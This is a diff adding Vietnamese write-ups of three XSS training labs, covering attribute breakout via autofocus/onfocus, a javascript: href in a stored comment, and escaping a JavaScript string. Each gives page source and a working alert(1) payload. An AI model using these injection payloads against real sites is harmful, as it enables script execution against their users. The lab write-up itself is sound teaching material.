@@ -518,3 +518,126 @@ Tuy nhiên hàm `replace` chỉ replace first element mà nó match, nên để 
   
 ![alt text](images/image-42.png)
 ![alt text](images/image-43.png)
+
+# Bài 11: Reflected XSS into attribute with angle brackets HTML-encoded
+
+Bài lab chứa 1 lỗ hổng `reflected XSS` trong chức năng `search` nơi dấu ngoặc nhọn đã được mã hóa HTML. Khai thác và gọi chức năng `alert()`
+
+Đầu tiên, ta sẽ thử tìm kiếm từ khóa bất kì trên thanh `search` của trang web, sau đó kiểm tra thử source 
+
+![alt text](images/image-44.png)
+
+Vì trang web đã thực hiện HTML-encode với dấu `< >` nên ta sẽ khai thác thông qua việc escape giá trị thuộc tính `value` của thẻ nơi mà input ta nhập được đưa vào.
+
+Payload:
+```
+" autofocus onfocus=alert(1) x="
+```
+`"`: đóng attribute của thuộc tính `value`
+
+`autofocus`: khi trang load thì phần tử tự động được focus, không cần người dùng tương tác
+
+`onfocus=alert(1)`: khi phần tử được focus -> thực thi JavaScript
+
+`x="`: đảm bảo cú pháp HTML hợp lệ
+
+Kết quả:
+
+![alt text](images/image-45.png)
+
+![alt text](images/image-46.png)
+
+# Bài 12: Stored XSS into anchor href attribute with double quotes HTML-encoded
+
+![alt text](images/image-47.png)
+
+Bài lab chứa 1 lỗ hổng `stored XSS` trong chức năng `comment`. Khai thác và gọi hàm `alert()` khi tên tác giả bình luận được nhấp vào
+
+Đầu tiên, thử comment payload XSS ta thấy nó đã bị hmtl-encode
+
+```
+<section class="comment">
+<p>
+    <img src="/resources/images/avatarDefault.svg" class="avatar">                            <a id="author" href="<test4">&lt;test2</a> | 11 April 2026
+</p>
+
+<p>&lt;test1</p>
+
+<p></p>
+</section>
+```
+
+Tuy nhiên, ở trường `website` thì input của ta không bị encode và nằm trong dấu `""`
+```
+<a id="author" href="<test4">&lt;test2</a> | 11 April 2026
+```
+
+Thử escape, thì ta thấy dấu `"` đã bị encode
+```
+<a id="author" href="&quot; <test">abc</a> | 11 April 2026
+```
+
+Tuy nhiên trong thẻ `<a>` ta thấy có thuộc tính `href` và dữ liệu được chèn trực tiếp vào, vì thế có thể inject trực tiếp `javascript pseudo-protocol` vào để biến `href` thành mã JavaScript
+
+```
+javascript:alert(1)
+```
+
+Kết quả:
+
+![alt text](images/image-48.png)
+
+# Bài 13: Reflected XSS into a JavaScript string with angle brackets HTML encoded
+
+![alt text](images/image-49.png)
+
+Bài lab chứa một lỗ hổng "reflected XSS" trong chức năng theo dõi truy vấn tìm kiếm, nơi dấu ngoặc nhọn đã được mã hóa. Khai thác và gọi chức năng `alert`
+
+Đầu tiên, thử nhập payload XSS vào ô tìm kiếm: `<test`
+
+Kiểm tra src:
+```
+<section class=blog-header>
+                        <h1>0 search results for '&lt;test'</h1>
+                        <hr>
+                    </section>
+                    <section class=search>
+                        <form action=/ method=GET>
+                            <input type=text placeholder='Search the blog...' name=search>
+                            <button type=submit class=button>Search</button>
+                        </form>
+                    </section>
+                    <script>
+                        var searchTerms = '&lt;test';
+                        document.write('<img src="/resources/images/tracker.gif?searchTerms='+encodeURIComponent(searchTerms)+'">');
+                    </script>
+```
+
+Ta thấy `<` đã bị html-encode. Ngoài ra, input của ta nhập được đem xử lí tại hàm này:
+
+```
+var searchTerms = '&lt;test';
+                        document.write('<img src="/resources/images/tracker.gif?searchTerms='+encodeURIComponent(searchTerms)+'">');
+```
+-> JavaScript context
+
+Input ta nhập nằm trong `' '`, vì vậy ta cần payload để escape như sau:
+
+```
+'; alert(1) //
+```
+
+Sau khi inject:
+```
+var searchTerm = '';alert(1)//';
+```
+`var searchTerm = '';`: hợp lệ
+
+`alert(1)`: chạy
+
+`//`: comment phần `'` ở sau
+
+Kết quả:
+
+![alt text](images/image-50.png)
+
